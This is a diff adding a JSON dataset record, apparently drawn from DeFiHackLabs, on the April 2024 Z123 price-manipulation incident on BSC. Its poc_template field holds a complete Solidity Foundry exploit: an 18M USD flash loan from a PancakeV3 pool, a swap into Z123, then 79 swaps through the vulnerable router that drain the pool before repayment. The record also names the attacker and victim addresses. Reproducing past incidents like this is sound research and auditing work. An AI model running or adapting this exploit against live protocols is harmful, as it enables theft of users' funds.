@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240422_z123",
+  "slug": "z123_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "Z123",
+  "attack_date": "2024-04-22",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Z123 - price manipulation - Lost: 136k USD - Lost: 136k USD",
+  "poc_template": "import \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ≈135k\n// Attacker : 0x3026C464d3Bd6Ef0CeD0D49e80f171b58176Ce32\n// Attack Contract : https://bscscan.com/address/0x61dd07ce0cecf0d7bacf5eb208c57d16bbdee168\n// Vulnerable Contract : https://bscscan.com/address/0xb000f121A173D7Dd638bb080fEe669a2F3Af9760\n// Attack Tx : https://bscscan.com/tx/0xc0c4e99a76da80a4cf43d3110364840151226c0a197c1728bb60dc3f1b3a6a27\n\n// @Analysis\n//\n// First, tokens are exchanged from a pool with normal ratios using USD.\n// Then, each subsequent swap burns liquidity from the pool, resulting in disproportionate token ratios that can be exploited for arbitrage.\n\ncontract Z123_exp is Test {\n    IERC20 z123_ = IERC20(0xb000f121A173D7Dd638bb080fEe669a2F3Af9760);\n    IPancakeV3Pool pancakeV3_ = IPancakeV3Pool(0x36696169C63e42cd08ce11f5deeBbCeBae652050);\n    IERC20 bsc_usd_ = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IPancakeRouter router_ = IPancakeRouter(payable(address(0x901c0967DF19fA0Af98Fd958E70F30301d7580dD)));\n    IPancakeRouter victim_ = IPancakeRouter(payable(address(0x6125c643a2D4A927ACd63C1185c6be902eFd5dC8)));\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 38_077_210);\n\n        bsc_usd_.approve(address(router_), type(uint256).max);\n        z123_.approve(address(router_), type(uint256).max);\n\n        bsc_usd_.approve(address(victim_), type(uint256).max);\n        z123_.approve(address(victim_), type(uint256).max);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"befor ack usdc balance = \", bsc_usd_.balanceOf(address(this)), bsc_usd_.decimals());\n        pancakeV3_.flash(address(this), 18_000_000 ether, 0, \"\");\n        emit log_named_decimal_uint(\n            \"after profit usdc balance = \", bsc_usd_.balanceOf(address(this)), bsc_usd_.decimals()\n        );\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes calldata data) public {\n        address[] memory path = new address[](2);\n        path[0] = address(bsc_usd_);\n        path[1] = address(z123_);\n        router_.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            18_000_000 ether, 1, path, address(this), block.timestamp\n        );\n\n        console.log(\"==== start attack====\");\n        path[0] = address(z123_);\n        path[1] = address(bsc_usd_);\n        for (int256 i = 0; i < 79; i++) {\n            victim_.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n                7125 ether, 1, path, address(this), block.timestamp\n            );\n        }\n        console.log(\"==== end attack====\");\n\n        //repay\n        bsc_usd_.transfer(address(pancakeV3_), 18_000_000 ether + fee0);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/Z123_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "136k USD"
+  }
+}
